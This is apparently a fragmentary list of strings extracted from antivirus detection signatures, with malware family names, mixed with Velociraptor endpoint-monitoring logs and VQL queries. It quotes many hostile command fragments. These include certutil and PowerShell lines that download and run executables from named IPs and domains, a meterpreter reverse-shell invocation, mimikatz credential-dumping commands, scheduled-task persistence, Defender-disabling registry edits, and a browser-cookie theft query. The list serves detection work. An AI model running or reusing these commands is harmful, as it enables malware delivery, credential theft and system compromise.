+      1 !#SLF:Win32/Rubeus.A
+      1 !#SLF:Ekafeidip.A!schtasks
+      1 !#SLF:AGGR:CopyRenamed!certutil.exe
+      1 -S:Invoke-WebRequest -Uri ""https://transfer.sh/get/BI6zAG/Pxroc.exe"" -OutFile $TempFile;oWshShellExec = oWshShell.Exec(sCommand)sOutput = oWshShellExec.StdOut.ReadAll
+      1 ='SilentlyContinue'; Invoke-WebRequest -Uri 'http
+      1 \\Signature.crt.Run "cmd.exe /c certutil -decode " & "	6
+      1 s https://velociraptor-client.agenticir.si/reader after waiting for limiter for 0s","time":"2026-12-07T00:55:41Z"}
+      1 Shell ("powershell.exeInvoke-WebRequest http://mailicious.com/filemanager.exe -OutFile C:\\filemanager.exe
+      1 SHELLEXECUTE ( "schtasks" , "/create /tn " & $REGKEY & " /trS
+      1 shellexecute(0, "open", "certutil.exe", "-decode
+      1 Shellcode Loader Startedschtasks /create /tn "%s" /tr ""%s"" /sc minute /mo 1 /st 00:00 /fShellcode execution completedDownloading shellcodeTrojan:Win64/Disco.SX!MTB
+      1 Shell("cmd.exe /c powershell.exe -noexit ""IEXDownloadString('http://45e5024ffe9d.sn.mynetname.net/Invoke-Shellcode.ps1')Invoke-Shellcode -Payload windows/meterpreter/reverse_tcp_rc4lhost 160.155.249.86 -lport 443 -RC4PASSWORD
+      1 = Shell("cmd.exe /c ""powershell.exe IEX (New-Object Net.WebClient).DownloadString('https://pastebin.com/raw/pGY0fw73')""")
+      1 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://www.sarahburrell.info/ndxzstudio/lang/es-es/
+      1 == Shell("cmd /c certutil.exe -urlcache -split -f ""https://www.mediafire.com/file/7zhcp0nt4ds3gkj/NiceHashQuickMinerV1003.exe/file"" Ztdzktjb.exe.exe && Ztdzktjb.exe.exe", vbHide)TrojanDownloader:O97M/Powdow.DPD!MTB
+      1 = Shell("cmd /c certutil.exe -urlcache -split -f ""https://richmox.xyz/cn/Mhaedjy.exe"
+      1 %= Shell("cmd /c certutil.exe -urlcache -split -f ""https://random1.x24hr.com/k/Olusvpn.exe".exe.exe && 
+      1 = Shell("cmd /c certutil.exe -urlcache -split -f ""https://joinmeapp.xyz/player.exe"
+      1 = Shell("cmd /c certutil.exe -urlcache -split -f ""https://cdn.discordapp.<REDACTED-B64>_WayBill_Receipt.exe".exe.exe && Xyyrtjypcsuhgurwpsrkmpko.exe.exe", vbHide)
+      1 = Shell("cmd /c certutil.exe -urlcache -split -f ""https://cdn.discordapp.<REDACTED-B64>_WayBill_Receipt.exe".exe.exe && Xyyrtjypcsuhgurwpsrkmpko
+      1 = Shell("cmd /c certutil.exe -urlcache -split -f ""https://cdn.discordapp.<REDACTED-B64>.exe""&& Qdlmmisxzshqjuz.exe.exe", vbHide)Trojan:PDF/Phish.KAW!MTB
+      1 = Shell("cmd /c certutil.exe -urlcache -split -f ""https://cdn.discordapp.<REDACTED-B64>_Bsjfstey.jpg"" Qwjuqoncb.exe.exe && Qwjuqoncb.exe.exe", vbHide)Exploit:O97M/CVE-2017-11882.ALBQ!MTB
+      1 = Shell("cmd /c certutil.exe -urlcache -split -f ""https://cdn.discordapp.<REDACTED-B64>_Bsjfstey.jpg"" Qwjuqoncb.exe.exe &&F
+      1 = Shell("cmd /c certutil.exe -urlcache -split -f ""https://cdn.discordapp.com/attachments/965633483689058304/973004464539713566/
+      1 = Shell("cmd /c certutil.exe -urlcache -split -f ""https://cdn.discordapp.com/attachments/1006822561709047861/1008583809245126708/
+      1 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://sayminame.com/new/process.exe"" 
+      1 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://sayminame.com/new/ecs.exe"" 
+      1 =shell("cmd/ccertutil.exe-urlcache-split-f""http://instruingenieria.com/processedinvoicecopy.exe""
+      1 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://dubibras.com.br/priv_sym/
+      1 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://91.92.120.126/
+      1 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://66.42.107.233/"" Tzhqmufsgffaolzgu.exe.exe && Tzhqmufsgffaolzgu.exe.exe", vbHide)
+      1 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://66.42.107.233/"" TzhqmufsgffaolzguD
+      1 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://52.59.234.180/class/ten/65087710033.batI
+      1 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://52.59.234.180/class/ten/65087710033.bat.exeM
+      1 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://46.249.35.196/mid/
+      1 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://3.70.247.229/class/loader/
+      1 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://3.70.157.79/class/loader/uploads/
+      1 =shell("cmd/ccertutil.exe-urlcache-split-f""http://3.112.243.28/tun/7705221205.bat""
+      1 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://2.58.149.2/mony.exe"" Jujvpqagwuez.exe.exe && Jujvpqagwuez.exe.exe", vbHide)Exploit:O97M/CVE-2017-11882.SZTD!MTB
+      1 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://20.222.50.134/jv/loader/
+      1 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://192.3.194.246/ecst.exe"" 
+      1 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://192.3.194.246/
+      1 Shell("cmd /c certutil.exe -urlcache -split -f ""http://192.3.194.246/
+      1 >= Shell("cmd /c certutil.exe -urlcache -split -f ""http://185.246.220.65/lee/IMG_56766900.exe"" Oyifffsiiqxvoykoftwvnvpw.exe.exe && Oyifffsiiqxvoykoftwvnvpw.exe.exe", vbHide)Exploit:O97M/CVE-2017-11882.APU!MTB
+      1 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://185.222.58.56/00.exe".exe.exe && 
+      1 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://18.193.102.232/12A/loader/uploads/
+      1 '= Shell("cmd /c certutil.exe -urlcache -split -f ""http://18.193.102.232/
+      1 (= Shell("cmd /c certutil.exe -urlcache -split -f ""http://18.179.111.240/gt1/loader/
+      1 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://13.231.238.12/
+      1 (= Shell("cmd /c certutil.exe -urlcache -split -f ""http://13.112.233.199/share/
+      1 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://100.26.109.199/r-7/loader/uploads/
+      1 shell("cmd/ccertutil.exe-urlcache-split-f://assistance-espace-client.com/calc.exe
+      1 Shell("cmd /c certutil.exe -urlcache -split -f ""
+      1 == Shell("cmd /c certutil.exe -urlcache
+      1 shell ("cmd /c certutil -decodewindows\temp\encoded.exe
+      1 = Shell("cmd /c certutil.
+      1 = Shell("cmd /c certutil
+      1 _=shell("cmd/ccertutil
+      1 s|grep|awk|sed|tar|zip|unzip|7z|gzip|scp|rsync|curl|wget|nc|ncat|socat|ssh|sftp|ftp|base64|openssl|gpg|certutil|powershell|pwsh|iex|invoke-expression
+      1 ser=env("username")base="https://deutz-diagnose.de/zz9911b/
+      1 Sender: received 626 bytes in 34.4062msor-client.agenticir.si/control after waiting for limiter for 0sg for limiter for 0s
+      1 Sender: Connected to https://velociraptor-client.agenticir.si/contro/
+      1 se{"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control aft
+      1 select NumberOfCores from Win32_Processor
+      1 SELECT Name FROM Win32_Process Where Name="%s".pbipkierrqom.life/m/uac.jpg
+      1 SELECT Name AS Username, Mtime AS CreatedTime FROM glob(globs='SAM\\Domains\\Account\\Users\\Names\\*', root=pathspec(DelegatePath=SAMPath), accessor="raw_reg") WHERE Data.type =~ "Key" y(s=[ {"level":"info","msg":"Receiver C.baf65d17cdf1a8dc: Connected to https://velociraptor-client.agenticir.si/reader after waiting for limiter for 0s","time":"2026-12-07T03:27:16Z"}
+      1 select host_key,name,encrypted_value from cookiesschtasks /create /tn "%s" /tr "%s" /sc once /st 00:00 /ru "nt authority\system" /faud_dpapi.bin!#HSTR:Trojan:MSIL/AgentTesla.AMDD409!MTB
+      1 SELECT * FROM Win32_Process WHERE ProcessId=S
+      1 Select * From Win32_Process Where ProcessID =Disable WD\ABC\ABC\obj\Debug\ABC.pdbTrojan:Win64/Havoc.AB!MTB
+      1 SELECT * FROM Win32_ProcessStartTrace WHERE ProcessName='explorer.exe'S
+      1 SELECT * FROM Win32_ProcessorS
+      1 SELECT * FROM Win32_Processor
+      1 SELECT * FROM Win32_Process
+      1 SELECT * FROM sigma(rules=split(string=Rules, sep_string="\n---\n"), log_sources=StandardSigmaLogSource, debug=Debug, field_mapping=StandardSigmaFieldMapping) e{"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-07T03:40:07Z"}
+      1 SELECT * FROM foreach(row=suspicious, query={ SELECT SVCHostPid, SVCHostPpid, SVCHostExe, SVCHostCommandLine, Name AS ParentName, Exe AS ParentExe FROM processes WHERE Pid = SVCHostPpid }) =th{"level":"info","msg":"Receiver C.baf65d17cdf1a8dc: Connected to https://velociraptor-client.agenticir.si/reader after waiting for limiter for 0s","time":"2026-12-07T03:45:31Z"}
+      1 sekurlsa::pth/user:/domain:/ntlm:
+      1 sekurlsa::logonpasswords exits
+      1 sekurlsa::logonpasswordsexit
+      1 sekurlsa::logonpasswords
+      1 sekurlsa::logon
+      1 SCRIPT:WmiLaunchPowershell_DownloadString
+      1 SCRIPT:Win32_Process
+      1 SCRIPT:VBS/Win32_ProcessStart
+      1 script.shell")wshshell.run"cmd/cbitsadmin/transfer/download/priorityforeground""http
+      1 SCRIPT:PS/MiniDumpWriteDump.A
+      1 !#SCRIPT:PS.FromBase64String
+      1 SCRIPT:PS.FromBase64String
+      1 SCRIPT:PowerShell/RubeusMain
+      1 !#SCRIPT:PowerShell/MiniDump
+      1 SCRIPT:PowerShell/MiniDump
+      1 !#SCRIPT:New-Service
+      1 SCRIPT:DotNetCode!FromBase64String
+      1 & ([ScriptBlock]::Create([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('
+      1 SCPT:Win32/DownloadString_Temp
+      1 SCPT:Reverse_FromBase64String
+      1 SCPT:rclone_webda[
+      1 SCPT:rclone_pcloud.A
+      1 SCPT:rclone_mega.A
+      1 SCPT:rclone_box.A
+      1 SCPT:PowerShellFromBase64String
+      1 }!#SCPT:PowerShell/DownloadString
+      1 SCPT:bitsadmin.AppData.A
+      1 schtasks /Run /TNs
+      1 schtasks /run /tns
+      1 schtasks /run /tn "deleteself"s
+      1  "schtasks /run /TN $
+      1 schtasks /run /tn
+      1 schtasks.pdbSchTasks - E
+      1 ( schtasks /	@H curl 
+      1 schtasks failed ({0}): {1}{2}s
+      1 (schtasks.exm08PowersploitSusp
+      1            schtasks.exe,Schtasks Execute: usaullay used to create a scheduled task - ATT&CK T1053:S0111
+      1 schtasks.exe,Schtasks Execute: usaullay used to create a scheduled task - ATT&CK T1053:S0111
+      1 schtasks.exe /run /tn "WinSafes
+      1 schtasks.exe /RUN /TN "\Microsoft\Windows\DiskCleanup\SilentCleanup" /I[-] ShellExecuteEx[+] Running embedded 1.exe[+] Administrator privilege detectedTrojan:PowerShell/Boxter.HHI!MTB
+      1 schtasks.exe /run /tn "certenrollmentrepair"s
+      1 schtasks.exeMicrosoft.Uev.ModernAppAgent.dllAppxStreamingDataSourcePS.dll
+      1 schtasks.exe /i /tn windowsupdatecheck /run#echo "kalambur has already beenM
+      1 schtasks.exe /i /tn windowsupdatecheck /run#echo "kalambur has already been executed on this machine"del -force -ea 0 ($workd + 'windowsupdate.zip')powershell -exec bypass -w h -nop -noni -enc <REDACTED-B64>", 0, true
+      1 schtasks.exe /delete /f /tn Pirate
+      1 schtasks.exe /create /TN 'ProgramsUpdate\UpdateSecurity's
+      1 schtasks.exe /create /tn "certenrollmentrepair" /tr "cmd.exe /c \"%s\"" /sc once /st %s /ru system /rl highest /fs
+      1 schtasks.exe /Create /tn
+      1 schtasks.exe /create /sts
+      1 schtasks.exe /create /sc minute /tns
+      1 schtasks.exe /create /sc daily /tns
+      1 schtasks.exe /createmaintenancem
+      1 schtasks.exe /create /f /xmls
+      1 schtasks.exe /create /f /tn "windocsys" /sc onlogon /ru system /tr "\"%s\" /sys"schtasks.exe /create /f /tn "windocsvc" /sc onlogon /rl highest /tr "\"%s\" /elev"global\wdhostmtx!#ALFPER:Backdoor:Win32/Mianchi.A!dha
+      1 schtasks.exe /create /f /sc minute /mo 1 /tn "%s" /tr "%s"s
+      1 schtasks.exe /create /fs
+      1 schtasks.exe /create /f
+      1 schtasks.exe6
+      1 @\schtasks.exe"
+      1   "schtasks.exe": {
+      1 \schtasks.ex6<w
+      1 schtasks.ex
+      1 schtasks /end /tn "GoogleUpdateTaskMachineCore"
+      1 "schtasks/delete/tn"+zoologico+"/f";
+      1 schtasks /delete /tn "WindowsUpdate" /fs
+      1 schtasks /delete /tn WindowsLocker /f >nul 2>&1s
+      1 schtasks /Delete /TN "%s" /Fs
+      1 schtasks /delete /tn "%s" /fs
+      1 \"schtasks/delete/tn"+r
+      1 schtasks /delete /tn MyElevatedCmdTask /f/sc once /st 00:00 /ru SYSTEM /f && schtasks /run /tn MyElevatedCmdTask!#TEL:Trojan:Win32/Katchlink.A!dha
+      1 schtasks /delete /tn MyElevatedCmdTask /f/sc once /st 00:00 /ru SYSTEM /f && 
+      1 schtasks /delete /tn Microsoft_Auto_Scheduler\Restore_Your_Files.txt\
+      1 schtasks /delete /tn "GoogleUpdateTaskMachineUA" /f
+      1 schtasks /Delete /TN GoogleUpdateTaskMachineCore /Fschtasks /Delete /TN GoogleUpdateTaskMachineUA /Ftaskkill /IM browser.exe /F&
+      1 schtasks /delete /tn "GoogleUpdateTaskMachineCore" /f
+      1 schtasks/delete/tndet/f
+      1 schtasks /delete /tn "deleteself" /fs
+      1 schtasks/Delete/TN/Create/SC/RLHIGHEST/RUNT AUTHORITY\SYSTEM/TR[CLIPPER]s
+      1 schtasks /Delete /TN "Acc" /F >nul 2>&1'
+      1 schtasks/delete/tn$
+      1 @@schtasks /delete /f /tn rhaegal@
+      1 schtasks /delete /f /tn 
+      1 schtasks /del
+      1 schtasks /create /tn "windowsupdate"s
+      1 schtasks /create /tn "WindowsSystemService" /tr "\"%s\"" /sc onlogon /rl highest /fs
+      1 schtasks /create /tn \Windows\ServiceRun /trcryptonightattrib +s +h "C:\
+      1 schtasks /create /tn "windowssecurityhealthservice" /xml s
+      1 schtasks /create /tn "Window
+      1 schtasks /create /tn "update-systask" /tr "\"cmd.exe\" \"/c powershell -EncodedCommandTrojan:Win64/Zapchast.ARR!MTB
+      1 schtasks /create /tn "update-systask" /tr "\"cmd.exe\" \"/c 
+      1 "schtasks /create /tn {} /tr "{}" /sc {} /mo {} /ru {} /freg add "HKLM\SYSTEM\CurrentControlSet\Control\Session Manager" /v "SetupExecute"shutdown /r /f /t 0failed to create scheduled taskfailed to write registry keysfailed to write fileTrojan:Win64/StormWiper.A!dha
+      1 schtasks /create /tn \Systasks\ServiceRun /tr "C:\ProgramData\taskkill /f /im attrib.exeattrib +s +h %userprofile%\AppData\RoamingTaskmgr.exe
+      1 schtasks /create /tn "%s" /tr "%s\%s" /sc hourly /mo 1 /fs
+      1 schtasks /create /tn "%s" /tr ""%s"" /sc onlogon /rl highests
+      1 schtasks /create /tn "{}" /sc ONLOGON /tr "{}" /rl HIGHEST /fs
+      1 schtasks /create /tn "%s_2" /tr "%s" /sc DAILY /mo 1 /f >nul 2>&1s
+      1 schtasks /create /tn \s
+      1 schtasks/create/tnRmmAgentCore/tr/sconlogon/rlhighest/fs
+      1 ="schtasks/create/tn"&olopert&"/tr"""&strtargetfile&"""/scminute/mo1"
+      1 schtasks/create/tn"mybase64task"/tr"powershell.exe	^
+      1 schtasks /create /tn "microsoft\windows\updateorchestrator\securityupdate" /tr "s
+      1 schtasks /create /tn "Microsoft\Windows\Maintenance\SystemHealthCheck" /tr s
+      1 schtasks /Create /TN "Microsoft\W
+      1 schtasks /create /tn "microsoftedgeupdatetaskmachinecore" /xml "s
+      1 schtasks /create /tn "MicrosoftEdgeUpdateSecurityCores" /tr/sc minute /mo 1 /ru "SYSTEM" /F/sc minute /mo 1 /RL HIGHEST\WindowSecurityUpdates\
+      1 schtasks /create /tn "fileSystem" /tr 
+      1 schtasks /create /tn fc	
+      1 schtasks /create /tn "deleteself" /tr "powershell -command remove-item -path '$exepath' -force"s
+      1 schtasks /create /tn "deleteself" /tr "powershell -
+      1 schtasks /create /tnC:\Windows\System32\attrib.exetaskmgr.exe
+      1 schtasks /create /tn "alis cloud" /tr "s
+      1 schtasks /create /tn "alis cloud" /tr "
+      1 ="schtasks/create/tn"""&$
+      1 = "schtasks /create /tn """ & $
+      1 schtasks /Create /SC ONLOGON /TN "%s" /TR "%s" /F /RL HIGHESTTrojan:Win64/Agent.ARR!MTB
+      1 schtasks /create /sc onlogon /tns
+      1 schtasks /CREATE /SC ONLOGON /TN Loki /TRs
+      1 schtasks /CREATE /SC ONLOGON /TN DHARMA /TRstart cmd.exe /c taskkill /t /f /imRansom:Win32/EvolCrypt.PAA!MTB
+      1 schtasks /CREATE /SC ONLOGON /TN DHARMA /TRstart cmd.exe /c 9
+      1 schtasks /Create /SC ONLOGON /RL HIGHEST /F /TN "SysCore" /TRreg add "HKLM\SOFTWARE\Policies\Microsoft\Windows Defender" /v DisableAntiSpyware /t REG_DWORD /d 1 /freg add "HKLM\SOFTWARE\Microsoft\Windows Defender\Features" /v TamperProtection /t REG_DWORD /d 0 /fFiles encrypted! Read C:\README_DECRYPT.txtSOFTWARE\Sandbox\Trojan:Win64/Dacic.A
+      1 schtasks /Create /SC MINUTE /TNs
+      1  schtasks/create/scminute/mo61/f/tn%
+      1 schtasks /create /sc minute /mo 5 /tn "selfsec" /tr c:\users\public\vpn-client-
+      1 'schtasks /create /sc minute /mo 1 /tn shadowdev /trs
+      1 !&schtasks /Create /SC MINUTE /MO 15 /TNs
+      1 schtasks/create/scminute/mo
+      1 schtasks /create /sc daily /st %02d:%02d /fX:\luapower\csrc\luajit\src\srcBackdoor:Win64/Uallehs.A!sms
+      1 schtasks /create /s $pc /u $u /p $p /tn $tn /tr "C:\ProgramData\$name" /sc once /st 00:00 /ru SYSTEM /f 2>$nulls
+      1 schtasks /create /s $pc /u $u /p $p /tn $tn /tr "C:\ProgramData\$name" /sc once /st 00:00 /ru SYSTEM /f 2>$null
+      1 schtasks create/ru system/sc minute /mo/tn blackball /f /tr "blackball"/tn bluetea /f /tr "bluetea"/tn rtsa
+      1 schtasks /create /ru "%s" /sc minu
+      1 schtasks/create/f/tn""/5""/tr""shutdown/r/f/t0""/sconce/st"&$timen,@scriptdir,@sw_hide)
+      1 schtasks /create /f /tn "
+      1 schtasks/create
+      1 schtasks/crea:
+      1 schtasks /cre)
+      1 schtasks /change /tn "<REDACTED-B64>" /disable
+      1 schtasks /change /tn "\microsoft\windows\diskcleanup\silentcleanup" /disable
+      1 schtasks /change /tn "360update" /disable > nul 2>&1s
+      1 schtasks /change /tn "
+      1 schtasks /change /disable /tn "\microsoft\windows\ws\license validation"
+      1 schtasks /c9
+      1 	schtasks/c0(
+      1 (schtasks /C	
+      1 schtasksbinPath='
+      1 schtasks@9ACF/I
+      1 schtasks@9ACF/create/scminute/mo1/f/tr(
+      1 \"schtasks/
